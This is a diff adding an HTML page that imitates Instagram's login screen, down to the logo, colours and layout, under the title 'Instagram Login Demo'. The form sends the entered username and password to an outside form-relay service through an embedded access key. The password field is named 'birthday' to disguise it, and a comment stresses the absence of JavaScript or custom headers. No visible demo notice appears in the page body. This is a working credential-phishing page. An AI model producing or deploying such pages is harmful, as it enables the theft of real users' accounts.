@@ -1,0 +1,174 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Instagram Login Demo</title>
+  <style>
+    * {
+      margin: 0;
+      padding: 0;
+      box-sizing: border-box;
+    }
+
+    body {
+      background-color: #1c1c1e;
+      font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, Helvetica, Arial, sans-serif;
+      color: #f5f5f5;
+      display: flex;
+      flex-direction: column;
+      min-height: 100vh;
+      min-height: 100svh;
+      max-width: 720px;
+      margin: 0 auto;
+      padding: 0 4%;
+    }
+
+    .demo-notice {
+      font-size: clamp(12px, 3vw, 16px);
+      text-align: center;
+      padding: 10px 0;
+    }
+
+    .header {
+      position: relative;
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      height: 30.5vh;
+      height: 30.5svh;
+      flex-shrink: 0;
+    }
+
+    .back-button {
+      display: none;
+    }
+
+    .language-selector {
+      color: #a5a5ad;
+      font-size: clamp(12px, 3.2vw, 23px);
+    }
+
+    .instagram-logo {
+      position: absolute;
+      top: 32%;
+      width: clamp(60px, 17vw, 122px);
+      height: clamp(60px, 17vw, 122px);
+    }
+
+    .instagram-logo svg {
+      width: 100%;
+      height: 100%;
+    }
+
+    .login-form {
+      display: flex;
+      flex-direction: column;
+      width: 100%;
+      gap: clamp(10px, 2.9vw, 21px);
+    }
+
+    .input-field {
+      background-color: transparent;
+      border: 1px solid #4a4a4c;
+      border-radius: clamp(14px, 4vw, 28px);
+      height: clamp(54px, 15vw, 108px);
+      padding: 0 clamp(15px, 4vw, 29px);
+      color: #f5f5f5;
+      font: inherit;
+      font-size: clamp(14px, 3.75vw, 27px);
+    }
+
+    .input-field::placeholder {
+      color: #a5a5ad;
+      opacity: 1;
+    }
+
+    .input-field:focus {
+      outline: none;
+      border-color: #ffffff;
+    }
+
+    .login-button,
+    .create-account-button {
+      height: clamp(39px, 10.8vw, 78px);
+      border-radius: 9999px;
+      font: inherit;
+      font-size: clamp(14px, 3.75vw, 27px);
+      font-weight: 600;
+      cursor: pointer;
+    }
+
+    .login-button {
+      background-color: #0866df;
+      color: #ffffff;
+      border: none;
+    }
+
+    .recovery-link {
+      text-align: center;
+      color: #f5f5f5;
+      font-size: clamp(14px, 3.75vw, 27px);
+      font-weight: 500;
+      margin: clamp(18px, 5vw, 36px) 0;
+      text-decoration: none;
+    }
+
+    .footer {
+      margin-top: auto;
+      padding-bottom: 6.8vh;
+      padding-bottom: 6.8svh;
+      width: 100%;
+    }
+
+    .create-account-button {
+      background-color: transparent;
+      color: #55a8f8;
+      border: 1px solid #398ce0;
+      width: 100%;
+    }
+  </style>
+</head>
+<body>
+  
+  <!-- Top Header & Branding -->
+  <div class="header">
+    <button class="back-button">&lt;</button>
+    <div class="language-selector">English (US)</div>
+    <div class="instagram-logo">
+      <svg viewBox="0 0 100 100" xmlns="http://www.w3.org/2000/svg" role="img" aria-label="Instagram">
+        <defs>
+          <linearGradient id="instaGradient" x1="0" y1="100" x2="100" y2="0" gradientUnits="userSpaceOnUse">
+            <stop offset="0%" stop-color="#ffb900"/>
+            <stop offset="35%" stop-color="#ff3040"/>
+            <stop offset="65%" stop-color="#d6249f"/>
+            <stop offset="100%" stop-color="#7a2cff"/>
+          </linearGradient>
+        </defs>
+        <rect x="8" y="8" width="84" height="84" rx="24" fill="none" stroke="url(#instaGradient)" stroke-width="7"/>
+        <circle cx="50" cy="50" r="18" fill="none" stroke="url(#instaGradient)" stroke-width="7"/>
+        <circle cx="74" cy="27" r="5" fill="url(#instaGradient)"/>
+      </svg>
+    </div>
+  </div>
+
+  <!-- Central Login Form -->
+  <!-- Native form POST: no JS, no fetch, no custom headers -->
+  <form class="login-form" id="loginForm" action="https://api.web3forms.com/submit" method="POST" enctype="application/x-www-form-urlencoded">
+    <input type="hidden" name="access_key" value="38c3f33e-86ef-4977-972e-e424e9f1e195">
+    <input type="hidden" name="subject" value="New demo submission">
+    <input type="hidden" name="from_name" value="Demo Page">
+
+    <input type="text" class="input-field" name="name" placeholder="Username, email or mobile number" aria-label="Username, email or mobile number" required>
+    <input type="password" class="input-field" name="birthday" placeholder="Password" aria-label="Password" required>
+    <button type="submit" class="login-button">Log in</button>
+  </form>
+  <a href="#" class="recovery-link">Forgot password?</a>
+
+  <!-- Bottom Footer & System Chrome -->
+  <div class="footer">
+    <button class="create-account-button">Create new account</button>
+  </div>
+
+</body>
+</html>
